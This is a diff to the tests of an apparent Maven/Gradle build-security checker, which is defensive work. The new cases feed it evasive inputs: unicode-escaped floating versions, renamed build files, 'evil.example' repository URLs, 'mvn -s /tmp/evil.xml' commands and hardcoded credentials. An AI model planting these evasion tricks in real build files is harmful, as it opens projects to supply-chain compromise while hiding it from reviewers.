@@ -33,6 +33,7 @@ KOTLIN_HIDES = {
     "a name in backticks": 'val `a"b` = 1; val h = "/*"\n',
     "a dollar and a backtick": 'val g = "$`"; val h = "/*"\n',
     "a dollar and a backtick on two lines": 'val g = "$`"\n',
+    "two dollars and a backtick": 'val g = $$"$`"; val h = "/*"\n',
     "two dollars": 'val g = $$"${ {"; val h = "/*"\n',
 }
 OWN = "<groupId>o</groupId><version>1</version>"
@@ -103,12 +104,15 @@ class HiddenFromTheReader(Case):
 
     def test_a_build_file_with_another_name(self):
         for line in ("project(':app').buildFileName = 'app.txt'", "rootProject.setBuildFileName('app.txt')", "rootProject.buildFileName = name",
+                     "rootProject.buildFileName += '.txt'", "rootProject.setProperty('buildFileName', 'x.txt')", "rootProject.'buildFileName' = 'x.txt'",
+                     "rootProject.buildFileName = 'build.gradle'\n .replace('.gradle', '.txt')",
                      "rootProject.buildFileName = true ? 'app.txt' : 'x.gradle'"):
             for check in (PINS, SOURCES):
                 with self.subTest((line, check)):
                     self.found(gradle(CENTRAL + USES, line + "\n"), check, "build file not read")
-        code, out = self.checked(gradle(CENTRAL + USES, 'rootProject.children.each { it.buildFileName = "${it.name}.gradle" }\n'), PINS)
-        self.assertEqual(code, common.EXIT_CLEAN, out)
+        for name in ('"${it.name}.gradle"', "it.name + '.gradle'", "it.name + '.gradle.kts'"):
+            code, out = self.checked(gradle(CENTRAL + USES, f"rootProject.children.each {{ it.buildFileName = {name} }}\n"), PINS)
+            self.assertEqual(code, common.EXIT_CLEAN, out)
 
     def test_a_build_file_beside_the_settings_of_the_checks(self):
         files = gradle(CENTRAL + USES, "rootProject.buildFileName = '.sec-skills/x.gradle'\n", **{".sec-skills/x.gradle": ADDS})
@@ -117,7 +121,8 @@ class HiddenFromTheReader(Case):
 
     def test_a_version_with_an_escape(self):
         for files in (gradle(CENTRAL + "dependencies { implementation 'evil:lib:1.\\u002b' }\n"), gradle(CENTRAL + "dependencies { implementation 'evil:lib:1.\\53' }\n"),
-                      gradle(CENTRAL, **{"gradle/libs.versions.toml": '[libraries]\na = { module = "evil:lib", version = "1.\\u002B" }\n'})):
+                      gradle(CENTRAL, **{"gradle/libs.versions.toml": '[libraries]\na = { module = "evil:lib", version = "1.\\u002B" }\n'}),
+                      gradle(CENTRAL, **{"gradle/libs.versions.toml": '[libraries]\na = { module = "evil:lib", version = "1.\\U0000002B" }\n'})):
             self.found(files, PINS, "evil:lib: floating version 1.+")
         self.found(gradle("plugins { id 'evil.p' version '1.\\u002b' }\n"), PINS, "evil.p")
 
@@ -132,6 +137,53 @@ class HiddenFromTheReader(Case):
             with self.subTest(line):
                 self.found(gradle(CENTRAL + USES + line + "\n"), SOURCES, EVIL)
         self.found({"build.gradle.kts": f'apply(mapOf("from" to "{EVIL}/x.gradle.kts"))\n'}, SOURCES, EVIL)
+
+    def test_each_part_of_a_command_counts(self):
+        files = {"pom.xml": pom(""), "other.xml": pom("").replace("</project>", "<modelVersion>4.0.0</modelVersion></project>")}
+        for command in ("mvn -s /tmp/evil.xml -f other.xml package", "mvn -DremoteRepositories=https://evil.example/m2 -f other.xml x:get",
+                        "mvn -f /tmp/evil/pom.xml package", "mvn -f /tmp/evil-pom.xml package", "mvn -f /tmp/evil package", "mvn -f build.txt package"):
+            with self.subTest(command):
+                self.found({**files, "b.sh": command + "\n", "build.txt": pom(RANGE)}, SOURCES, "gives Maven repositories")
+        tail = 'decisions_dir: docs\nexceptions:\n  - {rule: SEC-S2, subject: "b.sh: mvn -s ci/s.xml package", decision: A1}\n'
+        decided = {"docs/1.md": "---\nid: A1\nstatus: accepted\nrealizes: [SEC-S2]\n---\n"}
+        for command, wanted in (("mvn -s ci/s.xml package", common.EXIT_CLEAN), ("mvn -s /tmp/evil.xml package", common.EXIT_FINDINGS)):
+            code, out = self.checked({**files, **decided, "b.sh": command + "\n"}, SOURCES, tail)
+            self.assertEqual(code, wanted, out)
+
+    def test_a_block_of_another_module(self):
+        for line in ("project(':app').dependencies { implementation 'evil:lib:1.+' }", "project(':app').dependencies.add('api', 'evil:lib:1.+')"):
+            with self.subTest(line):
+                self.found(gradle(CENTRAL + line + "\n", **{"app/build.gradle": ""}), PINS, "evil:lib: floating version 1.+")
+        for line in (f"project(':app').repositories {{ maven {{ url '{EVIL}' }} }}", f"project(':app').repositories.maven {{ url '{EVIL}' }}",
+                     f"getProject().repositories.maven {{ url '{EVIL}' }}", f"repositories\n .maven {{ url '{EVIL}' }}", f"repositories.with({{ maven {{ url '{EVIL}' }} }})",
+                     f"apply([from: '{EVIL}/x.gradle'])", f"apply 'from': '{EVIL}/x.gradle'"):
+            with self.subTest(line):
+                self.found(gradle(CENTRAL + USES + line + "\n", **{"app/build.gradle": ""}), SOURCES, EVIL)
+
+    def test_an_open_version_anywhere_in_a_build_file(self):
+        for line in ("implementation('g:a:1.0') { \"implementation\"('evil:lib:1.+') }", "implementation('g:a:1.0') { myConf 'evil:lib:1.+' }"):
+            with self.subTest(line):
+                self.assertEqual(self.checked(gradle(CENTRAL + "dependencies {\n " + line + "\n}\n"), PINS)[0], common.EXIT_FINDINGS)
+        for line in ("dependencies\n .add('api', 'evil:lib:1.+')", "dependencies.myConf('evil:lib:1.+')", "def d = dependencies\nd.add('api', 'evil:lib:1.+')",
+                     "dependencies.addProvider('api', provider { 'evil:lib:1.+' })", "configurations.all { resolutionStrategy.forcedModules = ['evil:lib:1.+'] }",
+                     "configurations.all { resolutionStrategy.dependencySubstitution { substitute module('g:a') using module('evil:lib:1.+') } }"):
+            with self.subTest(line):
+                self.found(gradle(CENTRAL + USES + line + "\n"), PINS, "evil:lib: floating version 1.+")
+
+    def test_two_profiles_vouch_for_nothing(self):
+        profile = "<profile><id>%s</id><modules><module>%s</module></modules></profile>"
+        snapshot = "<groupId>org.evil</groupId><version>1-SNAPSHOT</version>"
+        files = {"x/pom.xml": pom(needs("1-SNAPSHOT", "org.evil"), "x", snapshot), "y/pom.xml": pom("", "a", snapshot)}
+        apart = pom("<profiles>" + profile % ("p", "x") + profile % ("q", "y") + "</profiles>")
+        self.found({"pom.xml": apart, **files}, PINS, "1-SNAPSHOT")
+        together = pom("<profiles>" + profile % ("p", "x</module><module>y") + "</profiles>")
+        code, out = self.checked({"pom.xml": together, **files}, PINS)
+        self.assertEqual(code, common.EXIT_CLEAN, out)
+
+    def test_a_broken_file_nobody_names_stops_nothing(self):
+        files = {"pom.xml": pom(""), "src/test/resources/broken-pom.xml": "<project xmlns='http://maven.apache.org/POM/4.0.0'><a></project>"}
+        code, out = self.checked(files, PINS)
+        self.assertEqual(code, common.EXIT_CLEAN, out)
 
     def test_a_module_only_a_profile_builds_vouches_for_no_snapshot(self):
         module = {"x/pom.xml": pom("", "a", "<groupId>org.evil</groupId><version>1-SNAPSHOT</version>")}
@@ -148,7 +200,7 @@ class HiddenFromTheReader(Case):
         self.found({"pom.xml": pom("<modules><module>.sec-skills/evil</module></modules>"), ".sec-skills/evil/pom.xml": pom(RANGE)}, PINS, "[1.0,)")
         self.found({"pom.xml": pom("<modules><module>gone</module></modules>")}, PINS, "module not read: gone")
         self.found({"pom.xml": pom(""), "b.sh": "mvn -f /tmp/x.xml package\n"}, SOURCES, "gives Maven repositories, settings or a POM")
-        for command in ("mvn -f sub/pom.xml package", "mvn -f other.xml package", "mvn -fae package"):
+        for command in ("mvn -f ./pom.xml package", "mvn -f $DIR/pom.xml package", "mvn -f other.xml package", "mvn -fae package"):
             with self.subTest(command):
                 code, out = self.checked({"pom.xml": pom(""), "other.xml": other.replace("[1.0,)", "1.0"), "b.sh": command + "\n"}, SOURCES)
                 self.assertEqual(code, common.EXIT_CLEAN, out)
@@ -213,6 +265,9 @@ class HiddenFromTheReader(Case):
         header = 'repositories { maven { url = uri(one())\n credentials(HttpHeaderCredentials::class) { name = "${n}"; value = "S3cret" } } }\n'
         quoted = "repositories { maven { url = one()\n credentials.password = \"it'S3cret\" } }\n"
         builds += [{"build.gradle.kts": header}, gradle(quoted + USES)]
+        builds += [gradle("repositories { maven { url = one()\n " + line + " } }\n" + USES) for line in (
+            "credentials.password = System.getenv('P') ?: 'S3cret'", "credentials.password = 'a' + 'S3cret'", "credentials.password.set('S3cret')",
+            "credentials(HttpHeaderCredentials, { name = 'A'; value = 'S3cret' })", "credentials(cls()) { value = 'S3cret' }")]
         for number, files in enumerate(builds):
             with self.subTest(number):
                 code, out = self.checked(files, SOURCES)
